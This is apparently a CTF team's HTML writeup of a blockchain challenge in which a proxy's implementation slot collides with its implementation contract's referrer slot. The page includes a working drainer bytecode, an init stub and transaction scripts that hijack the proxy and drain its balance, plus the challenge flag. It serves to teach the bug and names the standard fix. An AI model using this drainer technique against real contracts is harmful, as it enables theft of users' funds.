@@ -1,0 +1,278 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Referral Program · platypwnies 2026 writeup · NXT_CTFS</title>
+<meta name="description" content="The proxy's implementation slot collides with the implementation's latestReferrer slot, so a referral write overwrites the implementation pointer with a drainer contract." />
+<link rel="icon" href="../images/brand/logo-v2.png" type="image/png" />
+<link rel="stylesheet" href="../css/fonts.css?v=80d02232" />
+<link rel="stylesheet" href="../css/base.css?v=158fffd0" />
+<link rel="stylesheet" href="../css/components.css?v=2f973cf7" />
+<link rel="stylesheet" href="../css/pages.css?v=15906e9c" />
+<script>document.documentElement.classList.add('js');</script>
+</head>
+<body>
+
+<nav class="nav" id="nav">
+  <div class="container nav-inner">
+    <div class="nav-id">
+      <a href="../index.html#top" class="brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span class="brand-name">NXT_CTFS</span>
+      </a>
+    </div>
+    <div class="nav-links">
+      <a href="../writeups.html" class="is-active">writeups</a>
+      <a href="../index.html#team">team</a>
+      <a href="../index.html#shell">try a box</a>
+      <a href="../index.html#join">join</a>
+    </div>
+    <div class="nav-cta">
+      <a href="../index.html#join" class="btn btn-secondary">Join us</a>
+      <button class="nav-toggle" id="navToggle" aria-label="Toggle menu" aria-expanded="false">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <line x1="4" y1="7" x2="20" y2="7"></line>
+          <line x1="4" y1="12" x2="20" y2="12"></line>
+          <line x1="4" y1="17" x2="20" y2="17"></line>
+        </svg>
+      </button>
+    </div>
+  </div>
+  <div class="mobile-panel" id="mobilePanel">
+    <a href="../writeups.html">writeups</a>
+    <a href="../index.html#team">team</a>
+    <a href="../index.html#shell">try a box</a>
+    <a href="../index.html#join">join</a>
+  </div>
+</nav>
+
+<div class="wu-progress" aria-hidden="true"><div class="wu-progress-bar" id="wuProgress"></div></div>
+  <main class="page-main container" id="top">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../index.html#top">nxt_ctfs</a> <span aria-hidden="true">/</span> <a href="../writeups.html">writeups</a> <span aria-hidden="true">/</span> <a href="../events/platypwnies-2026.html">platypwnies-2026</a> <span aria-hidden="true">/</span> <span>referral-program</span></nav>
+
+  <header class="page-head">
+    
+    <div class="page-head-body">
+      <h1>Referral Program <span class="page-sub">proxy storage collision</span></h1>
+      <div class="page-meta"><span class="wu-cat wu-cat-blockchain">blockchain</span></div>
+      
+      <div class="wu-flagrow">
+        <span class="wu-flagrow-k">flag</span>
+        <code id="wuFlag">PP{st0r4g3_c0ll1s10n_r3f3rr4l::xNasZukTMiNJ}</code>
+        <button type="button" class="wu-copy" data-copy="#wuFlag" aria-label="Copy flag">copy</button>
+      </div>
+    </div>
+  </header>
+
+    <div class="wu-layout">
+    <article class="wu-article">
+<blockquote>
+<p><code>PP{st0r4g3_c0ll1s10n_r3f3rr4l::xNasZukTMiNJ}</code></p>
+</blockquote>
+<h2 id="summary"><a class="wu-anchor" href="#summary" aria-hidden="true">#</a>Summary</h2>
+<p><code>PlatyVault v2</code> is a hand-rolled upgradeable proxy. <code>Proxy</code> stores <code>implementation</code> in
+<strong>slot 0</strong> and <code>admin</code> in <strong>slot 1</strong>; the implementation contract <code>Chal</code> stores
+<code>latestReferrer</code> in <strong>slot 0</strong> too. Because the proxy <code>delegatecall</code>s into <code>Chal</code>, the two
+layouts <strong>collide</strong>: <code>Chal.deposit(referrer)</code> writes <code>latestReferrer = referrer</code>, which —
+through the delegatecall — overwrites the proxy&#39;s <code>implementation</code> pointer with an
+attacker-chosen address. The unreachable <code>upgradeTo()</code> (admin is <code>Setup</code>) is therefore not
+needed: the referral write <em>is</em> the upgrade primitive. Pointing the implementation at a
+drainer contract and calling the proxy makes it <code>delegatecall</code> our code with the proxy&#39;s
+100 ETH balance, which we send to ourselves.</p>
+<p>Win condition: <code>Setup.isSolved()</code> → <code>address(TARGET).balance == 0</code>.</p>
+<h2 id="solution-exploit"><a class="wu-anchor" href="#solution-exploit" aria-hidden="true">#</a>Solution / Exploit</h2>
+<p>Source: <code>contracts/Proxy.sol</code>, <code>contracts/Chal.sol</code>, <code>contracts/Setup.sol</code>, exploit
+<code>referral_exploit.py</code>.</p>
+<h3 id="step-1-the-storage-collision"><a class="wu-anchor" href="#step-1-the-storage-collision" aria-hidden="true">#</a>Step 1 — the storage collision</h3>
+<p><code>Proxy</code>:</p>
+<figure class="wu-code wu-code-output" data-lines="12">
+      <figcaption>
+        
+        <span class="wu-code-lang">solidity</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-solidity">address public implementation;   // slot 0
+address public admin;            // slot 1
+
+constructor(address _implementation) {
+    implementation = _implementation;
+    admin = msg.sender;
+}
+
+function upgradeTo(address newImplementation) external {
+    require(msg.sender == admin, &quot;Only admin&quot;);
+    implementation = newImplementation;
+}</code></pre>
+      
+    </figure><p><code>Chal</code>:</p>
+<figure class="wu-code wu-code-output" data-lines="12">
+      <figcaption>
+        
+        <span class="wu-code-lang">solidity</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-solidity">address public latestReferrer;                 // slot 0  &lt;-- collides with implementation
+mapping(address =&gt; uint256) public balances;   // slot 1  &lt;-- collides with admin
+mapping(address =&gt; uint256) public referrals;
+
+function deposit(address referrer) external payable {
+    require(referrer != msg.sender, &quot;No self referrals&quot;);
+    balances[msg.sender] += msg.value;
+    if (referrer != address(0)) {
+        referrals[referrer]++;
+        latestReferrer = referrer;             // writes proxy slot 0 when delegatecalled
+    }
+}</code></pre>
+      
+    </figure><p><code>Setup</code> deploys the pair and seeds 100 ETH:</p>
+<figure class="wu-code wu-code-output" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">solidity</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-solidity">Proxy proxy = new Proxy(address(new Chal()));
+TARGET = Chal(address(proxy));
+TARGET.deposit{value: 100 ether}(address(0));</code></pre>
+      
+    </figure><p>(<code>referrer == address(0)</code> on the seed call, so it does not touch <code>latestReferrer</code>.)</p>
+<h3 id="step-2-a-12-byte-drainer"><a class="wu-anchor" href="#step-2-a-12-byte-drainer" aria-hidden="true">#</a>Step 2 — a 12-byte drainer</h3>
+<p>Runtime: <code>CALL(gas, caller, selfbalance, 0, 0, 0, 0)</code>. In the delegatecall context,
+<code>SELFBALANCE</code> is the <strong>proxy&#39;s</strong> balance and <code>CALLER</code> is the player, so a bare call sends the
+proxy&#39;s whole balance to the player.</p>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">DRAINER_RUNTIME = <span class="hljs-built_in">bytes</span>.fromhex(<span class="hljs-string">&quot;6000600060006000&quot;</span> <span class="hljs-string">&quot;47&quot;</span> <span class="hljs-string">&quot;33&quot;</span> <span class="hljs-string">&quot;5a&quot;</span> <span class="hljs-string">&quot;f1&quot;</span> <span class="hljs-string">&quot;00&quot;</span>)</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc"><span class="hljs-comment">#                  PUSH1 0 x4         SELFBALANCE CALLER GAS CALL STOP</span></span></span></code></pre>
+      
+    </figure><p>Wrapped in a tiny init stub (<code>CODECOPY</code> + <code>RETURN</code>) so it can be deployed as a contract:</p>
+<figure class="wu-code" data-lines="5">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">DRAINER_INIT = (</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">    <span class="hljs-built_in">bytes</span>.fromhex(<span class="hljs-string">&quot;60&quot;</span>) + <span class="hljs-built_in">bytes</span>([<span class="hljs-built_in">len</span>(DRAINER_RUNTIME)]) + <span class="hljs-built_in">bytes</span>.fromhex(<span class="hljs-string">&quot;600c600039&quot;</span>)</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">    + <span class="hljs-built_in">bytes</span>.fromhex(<span class="hljs-string">&quot;60&quot;</span>) + <span class="hljs-built_in">bytes</span>([<span class="hljs-built_in">len</span>(DRAINER_RUNTIME)]) + <span class="hljs-built_in">bytes</span>.fromhex(<span class="hljs-string">&quot;6000f3&quot;</span>)</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">    + DRAINER_RUNTIME</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">)</span></span></code></pre>
+      
+    </figure><h3 id="step-3-overwrite-implementation-then-drain"><a class="wu-anchor" href="#step-3-overwrite-implementation-then-drain" aria-hidden="true">#</a>Step 3 — overwrite <code>implementation</code>, then drain</h3>
+<figure class="wu-code" data-lines="6">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-comment"># 1) deposit with referrer = drainer -&gt; latestReferrer (= proxy slot 0) := drainer</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">raw_tx(w3, acct, to=target_addr, data=proxy.encode_abi(<span class="hljs-string">&quot;deposit&quot;</span>, [drainer]))</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc"><span class="hljs-keyword">assert</span> proxy.functions.implementation().call().lower() == drainer.lower()</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc"></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc"><span class="hljs-comment"># 2) any call to the proxy now delegatecalls the drainer with the proxy&#x27;s balance</span></span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">raw_tx(w3, acct, to=target_addr, data=<span class="hljs-string">b&quot;&quot;</span>)</span></span></code></pre>
+      
+    </figure><p><code>deposit(drainer)</code> is called with <code>value=0</code> (so <code>balances[player]</code> gains nothing — irrelevant),
+<code>referrer = drainer != msg.sender</code>, so the write happens. The subsequent empty-calldata call
+hits <code>Proxy.fallback()</code>, which <code>delegatecall</code>s <code>implementation</code> (now the drainer). The drainer
+runs in the proxy&#39;s storage context and transfers <code>address(proxy).balance</code> to the caller.</p>
+<h3 id="run"><a class="wu-anchor" href="#run" aria-hidden="true">#</a>Run</h3>
+<figure class="wu-code" data-lines="5">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-7" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-7"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">RPC_URL=http://127.0.0.1:8545/&lt;uuid&gt; \</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">PRIVATE_KEY=&lt;player key&gt; \</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">SETUP_ADDRESS=&lt;setup addr&gt; \</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">FLAG=<span class="hljs-string">&#x27;PP{st0r4g3_c0ll1s10n_r3f3rr4l::xNasZukTMiNJ}&#x27;</span> \</span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">python3 referral_exploit.py</span></span></code></pre>
+      
+    </figure><h3 id="expected-output"><a class="wu-anchor" href="#expected-output" aria-hidden="true">#</a>Expected output</h3>
+<p>No raw run log was retained; below is the literal format of the script&#39;s <code>print</code> statements
+(not a captured transcript).</p>
+<figure class="wu-code wu-code-output" data-lines="7">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-8" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-8"><code class="language-text">[*] proxy 0x... balance 100000000000000000000 wei
+[*] implementation=0x... admin=0x...
+[+] drainer deployed at 0x... (runtime 600060006000600047335af100)
+[*] implementation is now 0x...
+[*] drain tx status=1, proxy balance now 0 wei
+[+] isSolved() = True
+FLAG: PP{st0r4g3_c0ll1s10n_r3f3rr4l::xNasZukTMiNJ}</code></pre>
+      
+    </figure><h2 id="flags"><a class="wu-anchor" href="#flags" aria-hidden="true">#</a>Flag(s)</h2>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-9" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-9"><code class="language-text">PP{st0r4g3_c0ll1s10n_r3f3rr4l::xNasZukTMiNJ}</code></pre>
+      
+    </figure><h2 id="notes-pitfalls"><a class="wu-anchor" href="#notes-pitfalls" aria-hidden="true">#</a>Notes / Pitfalls</h2>
+<ul>
+<li><strong>The bug is the missing gap / shared layout</strong>, not the referral logic itself. A real proxy
+pattern isolates implementation/admin slots (EIP-1967) precisely to avoid this; here both
+contracts start their storage at slot 0.</li>
+<li><strong><code>upgradeTo()</code> is a red herring.</strong> <code>admin == Setup</code>, so the honest upgrade path is
+unreachable — the collision in <code>deposit()</code> is the intended (and only) way in.</li>
+<li><strong>Order of writes.</strong> <code>balances[msg.sender] += msg.value</code> writes slot 1 (the <code>admin</code> slot
+under delegatecall) but only with <code>msg.value == 0</code> here, so <code>admin</code> is left intact; the
+<code>latestReferrer = referrer</code> assignment is what clobbers slot 0.</li>
+<li><strong><code>SELFBALANCE</code> picks up the proxy&#39;s balance, not the drainer&#39;s.</strong> That is the whole trick:
+the drainer contract itself holds nothing; it acts on the proxy&#39;s 100 ETH because it runs
+via <code>delegatecall</code>.</li>
+<li><strong>The drainer runtime is deliberately 12 bytes</strong> — small enough to hand-assemble and verify
+by eye (<code>PUSH1 0; PUSH1 0; PUSH1 0; PUSH1 0; SELFBALANCE; CALLER; GAS; CALL; STOP</code>).</li>
+</ul>
+
+    </article>
+    <nav class="wu-toc" aria-label="On this page">
+        <button type="button" class="wu-toc-toggle" aria-expanded="false">On this page</button>
+        <p class="wu-toc-h">On this page</p>
+        <ol><li><a href="#summary">Summary</a></li><li><a href="#solution-exploit">Solution / Exploit</a><ol class="wu-toc-sub"><li><a href="#step-1-the-storage-collision">Step 1 — the storage collision</a></li><li><a href="#step-2-a-12-byte-drainer">Step 2 — a 12-byte drainer</a></li><li><a href="#step-3-overwrite-implementation-then-drain">Step 3 — overwrite implementation, then drain</a></li><li><a href="#run">Run</a></li><li><a href="#expected-output">Expected output</a></li></ol></li><li><a href="#flags">Flag(s)</a></li><li><a href="#notes-pitfalls">Notes / Pitfalls</a></li></ol>
+      </nav>
+  </div>
+
+  <nav class="wu-pager" aria-label="More writeups">
+    <a class="wu-pager-link wu-pager-prev" href="public-money.html"><span class="wu-pager-dir">&larr; Previous</span><span class="wu-pager-name">Public Money, Public Exploits</span></a>
+    <a class="wu-pager-link wu-pager-next" href="reverse-image-search.html"><span class="wu-pager-dir">Next &rarr;</span><span class="wu-pager-name">Reverse Image Search</span></a>
+  </nav>
+</main>
+
+<footer class="footer container">
+  <div class="footer-grid">
+    <div>
+      <a href="../index.html#top" class="footer-brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span>NXT_CTFS</span>
+      </a>
+      <p class="footer-tag">A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="footer-col">
+      <h4>Connect</h4>
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+  </div>
+  <div class="footer-bottom">
+    <span>&copy; 2026 NXT_CTFS. All rights reserved.</span>
+    <span class="footer-hint">Two flags on this page. One is in the sandbox.</span>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=f4895203"></script>
+</body>
+</html>
